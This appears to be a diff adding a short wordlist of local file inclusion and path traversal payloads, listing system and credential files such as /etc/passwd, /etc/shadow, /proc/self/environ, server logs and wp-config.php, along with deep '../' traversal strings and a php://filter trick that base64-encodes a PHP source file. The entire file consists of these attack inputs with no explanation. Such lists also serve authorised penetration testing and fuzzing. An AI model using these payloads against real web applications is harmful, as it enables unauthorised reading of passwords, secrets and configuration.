@@ -1,0 +1,13 @@
+/etc/passwd
+/etc/hosts
+/proc/self/environ
+/var/log/apache2/access.log
+/var/log/auth.log
+../../../../../../../../../../../../etc/passwd
+../../../../../../../../../../../../etc/hosts
+../../../../../../../../../../../../windows/win.ini
+php://filter/read=convert.base64-encode/resource=index.php
+/etc/shadow
+/proc/version
+../../../etc/passwd
+/var/www/html/wp-config.php
